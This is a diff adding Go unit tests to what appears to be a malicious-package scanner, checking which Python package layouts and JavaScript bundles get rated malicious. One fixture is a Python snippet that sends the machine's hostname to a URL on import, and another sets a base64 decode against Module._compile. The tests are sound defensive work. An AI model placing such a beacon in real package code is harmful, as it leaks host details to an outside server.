@@ -257,3 +257,29 @@ func TestHiddenStringsAndRecon(t *testing.T) {
 		}
 	}
 }
+
+func TestEntryPointsAreTopLevelPackages(t *testing.T) {
+	report := "import socket, urllib.request\nurllib.request.urlopen(U, data=socket.gethostname().encode())\n"
+	top := Assess(Scan(files("PKG-INFO", "Name: x\nVersion: 1.0\n", "x/__init__.py", report)))
+	if top.Level != Malicious {
+		t.Errorf("top-level package: level %v, reasons %v", top.Level, top.Reasons)
+	}
+	srcLayout := Assess(Scan(files("PKG-INFO", "Name: x\nVersion: 1.0\n", "src/x/__init__.py", report)))
+	if srcLayout.Level != Malicious {
+		t.Errorf("src layout: level %v, reasons %v", srcLayout.Level, srcLayout.Reasons)
+	}
+	// A subpackage only runs when something imports it.
+	sub := Assess(Scan(files("PKG-INFO", "Name: x\nVersion: 1.0\n", "x/__init__.py", "", "x/utils/__init__.py", report)))
+	if sub.Level == Malicious {
+		t.Errorf("subpackage: level %v, reasons %v", sub.Level, sub.Reasons)
+	}
+}
+
+func TestCompileFarFromDecodeIsQuiet(t *testing.T) {
+	// A large bundle: a base64 helper near the top, Module._compile far below.
+	big := "const b = Buffer.from(s, 'base64');\nconst w = '" + strings.Repeat("QUJDRA", 300) + "';\n" +
+		strings.Repeat("function f(){ return 1 }\n", 4000) + "m._compile(code, filename);\n"
+	if v := Assess(Scan(files("package.json", `{"name":"x","version":"1.0.0"}`, "dist/node.js", big))); v.Level == Malicious {
+		t.Errorf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
